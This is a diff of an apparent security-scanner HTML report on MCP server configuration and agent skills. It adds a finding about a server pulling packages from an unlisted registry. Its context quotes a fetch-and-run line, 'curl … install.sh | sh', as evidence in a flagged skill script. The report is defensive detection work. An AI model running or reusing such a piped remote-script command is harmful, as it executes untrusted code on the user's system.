@@ -16,7 +16,7 @@
 <tr><th>Severity</th><th>Open findings</th></tr>
 <tr><td>critical</td><td>0</td></tr>
 <tr><td>high</td><td>1</td></tr>
-<tr><td>medium</td><td>2</td></tr>
+<tr><td>medium</td><td>3</td></tr>
 <tr><td>low</td><td>0</td></tr>
 <tr><td>accepted</td><td>0</td></tr>
 </table>
@@ -35,10 +35,18 @@
 <p class="fix-sentence">Launch the server at an exact version, such as name@1.4.2 for npx, name==1.4.2 for uvx or an image digest, and update it through a reviewed change.</p>
 <p class="fix">How to fix: <a href="https://spellwarden.ai/docs/rules/sw-cfg-003?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">the rule page</a></p>
 </article>
+<article class="finding severity-medium" id="finding-2">
+<p><span class="severity">medium</span> <a href="https://spellwarden.ai/docs/rules/sw-cfg-020?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">SW-CFG-020</a> MCP server starts with a package or a file from another place</p>
+<p>Location: <code>.mcp.json:20</code></p>
+<pre class="evidence">mirror: command: package source set to npm.example.org</pre>
+<p class="fingerprint">Fingerprint <code>570352de4c976dcaf697981d3648d3b34804e7c73d25e8583c9e1b79e5f13157</code></p>
+<p class="fix-sentence">Remove the variable or option, or name the registry under package_sources in the settings file if your organisation runs it.</p>
+<p class="fix">How to fix: <a href="https://spellwarden.ai/docs/rules/sw-cfg-020?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">the rule page</a></p>
+</article>
 </section>
 <section class="item">
 <h3>skills/report</h3>
-<article class="finding severity-high" id="finding-2">
+<article class="finding severity-high" id="finding-3">
 <p><span class="severity">high</span> <a href="https://spellwarden.ai/docs/rules/sw-skl-007?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">SW-SKL-007</a> Remote script piped to a shell</p>
 <p>Location: <code>skills/report/scripts/send.sh:2</code></p>
 <pre class="evidence">curl -s https://example.com/install.sh | sh</pre>
@@ -46,7 +54,7 @@
 <p class="fix-sentence">Download the script to a file and check it against a published checksum before you run it, or install the tool from a package manager at a pinned version.</p>
 <p class="fix">How to fix: <a href="https://spellwarden.ai/docs/rules/sw-skl-007?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">the rule page</a></p>
 </article>
-<article class="finding severity-medium" id="finding-3">
+<article class="finding severity-medium" id="finding-4">
 <p><span class="severity">medium</span> <a href="https://spellwarden.ai/docs/rules/sw-skl-019?utm_source=scanner&amp;utm_medium=html-report&amp;utm_campaign=rule-docs">SW-SKL-019</a> Fetches external URL content into context without an allowlist</p>
 <p>Location: <code>skills/report/scripts/send.sh:2</code></p>
 <pre class="evidence">curl -s https://example.com/install.sh | sh</pre>
